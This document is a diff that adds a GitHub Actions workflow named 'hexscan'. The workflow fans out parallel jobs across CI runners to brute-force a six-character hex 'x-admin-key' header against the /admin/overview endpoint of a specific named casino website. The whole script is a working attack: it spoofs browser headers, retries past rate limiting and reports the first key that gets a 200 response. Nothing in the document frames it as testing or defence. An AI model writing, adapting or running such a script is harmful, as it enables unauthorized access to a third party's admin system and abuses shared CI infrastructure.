@@ -1,0 +1,157 @@
+name: hexscan
+on:
+  workflow_dispatch:
+    inputs:
+      ks:
+        description: 'keyspace: h6u (6 uppercase hex) or h6l (6 lowercase hex)'
+        default: 'h6u'
+        required: true
+      lo:
+        description: 'first index (inclusive, decimal)'
+        required: true
+      hi:
+        description: 'last index (inclusive, decimal)'
+        required: true
+      njobs:
+        description: 'number of parallel jobs'
+        default: '16'
+        required: false
+      threads:
+        description: 'threads per job'
+        default: '64'
+        required: false
+      tag:
+        description: 'run tag'
+        default: 'scan'
+        required: false
+permissions:
+  contents: read
+jobs:
+  plan:
+    runs-on: ubuntu-24.04
+    outputs:
+      matrix: ${{ steps.mk.outputs.matrix }}
+    steps:
+      - id: mk
+        env:
+          LO: ${{ inputs.lo }}
+          HI: ${{ inputs.hi }}
+          NJOBS: ${{ inputs.njobs }}
+        run: |
+          python3 - <<'PY' >> "$GITHUB_OUTPUT"
+          import os, json, math
+          lo=int(os.environ["LO"]); hi=int(os.environ["HI"]); n=int(os.environ["NJOBS"])
+          tot=hi-lo+1
+          chunk=math.ceil(tot/n)
+          inc=[]
+          for j in range(n):
+              a=lo+j*chunk
+              if a>hi: break
+              b=min(hi,a+chunk-1)
+              inc.append({"j":j,"lo":a,"hi":b})
+          print("matrix="+json.dumps({"include":inc},separators=(",",":")))
+          PY
+  scan:
+    needs: plan
+    runs-on: ubuntu-24.04
+    timeout-minutes: 240
+    strategy:
+      fail-fast: false
+      max-parallel: 20
+      matrix: ${{ fromJSON(needs.plan.outputs.matrix) }}
+    steps:
+      - name: scan
+        shell: bash
+        env:
+          KS: ${{ inputs.ks }}
+          LO: ${{ matrix.lo }}
+          HI: ${{ matrix.hi }}
+          THREADS: ${{ inputs.threads }}
+          TAG: ${{ inputs.tag }}
+          JOB_IDX: ${{ matrix.j }}
+        run: |
+          python3 - <<'PY'
+          import os, sys, json, time, ssl, threading, http.client
+
+          KS = os.environ["KS"]; LO = int(os.environ["LO"]); HI = int(os.environ["HI"])
+          THREADS = int(os.environ.get("THREADS") or "64"); TAG = os.environ.get("TAG") or "scan"
+          JOB_IDX = os.environ.get("JOB_IDX") or "0"
+          HOST = "hathor.casino"
+          UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+          HDR = [("User-Agent", UA), ("Accept", "application/json, text/plain, */*"),
+                 ("Accept-Language", "lt-LT,lt;q=0.9,en-US;q=0.8,en;q=0.7"),
+                 ("Referer", "https://hathor.casino/admin.html"), ("Origin", "https://hathor.casino"),
+                 ("Connection", "keep-alive")]
+          ctx = ssl.create_default_context()
+          fmt = (lambda i: "%06X" % i) if KS == "h6u" else (lambda i: "%06x" % i)
+          lock = threading.Lock()
+          S = {"next": LO, "count": 0, "r429": 0, "anom": 0, "hit": None, "stop": False,
+               "t0": time.time(), "win": 0, "wint": time.time(), "lastlog": time.time()}
+
+          try:
+              import urllib.request
+              ip = urllib.request.urlopen("https://api.ipify.org", timeout=10).read().decode().strip()
+          except Exception:
+              ip = "iperr"
+          print("SINFO " + json.dumps({"tag": TAG, "j": JOB_IDX, "ks": KS, "lo": LO, "hi": HI, "threads": THREADS, "ip": ip}), flush=True)
+
+          def worker(tid):
+              conn = None
+              while True:
+                  with lock:
+                      if S["stop"] or S["next"] > HI:
+                          break
+                      i = S["next"]; S["next"] = i + 1
+                  cand = fmt(i)
+                  tries = 0; st = -1
+                  while tries < 6:
+                      tries += 1
+                      try:
+                          if conn is None:
+                              conn = http.client.HTTPSConnection(HOST, 443, timeout=20, context=ctx)
+                          conn.putrequest("GET", "/admin/overview", skip_accept_encoding=True)
+                          for a, b in HDR: conn.putheader(a, b)
+                          conn.putheader("x-admin-key", cand)
+                          conn.endheaders()
+                          r = conn.getresponse(); r.read(); st = r.status
+                      except Exception:
+                          try: conn.close()
+                          except Exception: pass
+                          conn = None
+                          if tries >= 6: st = -1
+                          else: time.sleep(0.2 * tries); continue
+                      if st == 429:
+                          with lock: S["r429"] += 1
+                          try: conn.close()
+                          except Exception: pass
+                          conn = None
+                          time.sleep(min(8, 1.0 * tries)); continue
+                      break
+                  with lock:
+                      S["count"] += 1; S["win"] += 1
+                      if st == 200 and S["hit"] is None:
+                          S["hit"] = {"ks": KS, "i": i, "cand": cand, "tag": TAG, "j": JOB_IDX}
+                          print("HIT " + json.dumps(S["hit"]), flush=True)
+                          S["stop"] = True
+                      elif st != 403 and st != 200:
+                          S["anom"] += 1
+                          print("ANOM " + json.dumps({"i": i, "cand": cand, "st": st}), flush=True)
+                      t = time.time()
+                      if t - S["lastlog"] >= 15:
+                          r = S["win"] / max(t - S["wint"], 0.1)
+                          print("PROG " + json.dumps({"tag": TAG, "j": JOB_IDX, "next": S["next"], "count": S["count"], "rate": round(r, 1), "r429": S["r429"], "anom": S["anom"]}), flush=True)
+                          S["win"] = 0; S["wint"] = t; S["lastlog"] = t
+              try:
+                  if conn: conn.close()
+              except Exception: pass
+
+          ths = [threading.Thread(target=worker, args=(t,), daemon=True) for t in range(THREADS)]
+          [t.start() for t in ths]
+          while any(t.is_alive() for t in ths):
+              time.sleep(1)
+          [t.join() for t in ths]
+          el = time.time() - S["t0"]
+          print("DONE " + json.dumps({"tag": TAG, "j": JOB_IDX, "ks": KS, "lo": LO, "hi": HI,
+                                       "count": S["count"], "elapsed": round(el, 1), "rate": round(S["count"] / max(el, 0.1), 1),
+                                       "r429": S["r429"], "anom": S["anom"], "hit": S["hit"]}), flush=True)
+          PY
